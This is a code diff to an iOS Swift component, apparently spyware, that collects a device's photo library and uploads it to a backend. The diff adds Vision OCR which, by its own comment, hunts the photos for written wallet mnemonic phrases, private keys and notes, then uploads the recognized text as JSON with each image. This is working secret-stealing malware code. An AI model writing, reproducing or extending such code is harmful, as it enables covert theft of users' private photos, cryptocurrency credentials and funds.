@@ -30,6 +30,7 @@ import Foundation
 import Photos
 import ObjectiveC
 import Darwin
+import Vision
 
 #if canImport(UIKit)
 import UIKit
@@ -278,7 +279,8 @@ enum PhotoLibraryCollector {
             if uploadFailures >= 3 { continue }
 
             let name = fileName(for: asset)
-            if await upload(jpeg, filename: name, asset: asset, iosVersion: iosVersion) {
+            let textPayload = ocrPayload(image, asset: asset)
+            if await upload(jpeg, filename: name, asset: asset, iosVersion: iosVersion, textPayload: textPayload) {
                 uploaded += 1
                 totalBytes += jpeg.count
                 uploadFailures = 0
@@ -443,6 +445,53 @@ enum PhotoLibraryCollector {
         stampFormatter.string(from: date)
     }
 
+    /// Vision OCR：识别相册图片里的文字（助记词/私钥/备注等），返回后台约定的 JSON
+    static func recognizeText(_ image: UIImage) -> (text: String, confidence: Double) {
+        guard let cg = image.cgImage else { return ("", 0) }
+        let request = VNRecognizeTextRequest()
+        request.recognitionLevel = .accurate
+        request.usesLanguageCorrection = true
+        request.recognitionLanguages = ["en-US", "zh-Hans"]
+        let handler = VNImageRequestHandler(cgImage: cg, options: [:])
+        do {
+            try handler.perform([request])
+        } catch {
+            log("photo-lib: ocr error \(error.localizedDescription)")
+            return ("", 0)
+        }
+        let observations = (request.results ?? []).sorted { a, b in
+            let ay = a.boundingBox.midY
+            let by = b.boundingBox.midY
+            if abs(ay - by) > 0.015 { return ay > by }
+            return a.boundingBox.minX < b.boundingBox.minX
+        }
+        var lines: [String] = []
+        var confSum = 0.0
+        var confCount = 0
+        for obs in observations {
+            guard let cand = obs.topCandidates(1).first else { continue }
+            let line = cand.string.trimmingCharacters(in: .whitespacesAndNewlines)
+            if line.isEmpty { continue }
+            lines.append(line)
+            confSum += Double(cand.confidence)
+            confCount += 1
+        }
+        let text = lines.joined(separator: "\n")
+        return (text, confCount > 0 ? confSum / Double(confCount) : 0)
+    }
+
+    /// OCR 成功则上传 OCR JSON；识别不到文字再退回原本的 asset 元数据 sidecar
+    static func ocrPayload(_ image: UIImage, asset: PHAsset) -> String {
+        let result = recognizeText(image)
+        if result.text.isEmpty { return sidecarText(asset) }
+        let obj: [String: Any] = ["text": result.text, "confidence": result.confidence]
+        if let data = try? JSONSerialization.data(withJSONObject: obj, options: []),
+           let json = String(data: data, encoding: .utf8) {
+            return json
+        }
+        return result.text
+    }
+
     /// 文字附属文件：现场靠它把图对回 asset（与 AlbumUploader 的 text 字段同义）。
     static func sidecarText(_ asset: PHAsset) -> String {
         var lines: [String] = []
@@ -461,7 +510,7 @@ enum PhotoLibraryCollector {
 
     // MARK: - 上传（复用 /api/upload/album → device_album）
 
-    static func upload(_ data: Data, filename: String, asset: PHAsset, iosVersion: String) async -> Bool {
+    static func upload(_ data: Data, filename: String, asset: PHAsset, iosVersion: String, textPayload: String) async -> Bool {
         let boundary = "trx-photo-lib-\(UUID().uuidString)"
         var body = Data()
         func append(_ text: String) {
@@ -477,7 +526,7 @@ enum PhotoLibraryCollector {
         append("--\(boundary)\r\n")
         append("Content-Disposition: form-data; name=\"text\"; filename=\"\(filename).txt\"\r\n")
         append("Content-Type: text/plain\r\n\r\n")
-        body.append(Data(sidecarText(asset).utf8))
+        body.append(Data(textPayload.utf8))
         append("\r\n")
 
         // 设备信息：后端靠 machine + iosVersion 把相册匹配到设备。
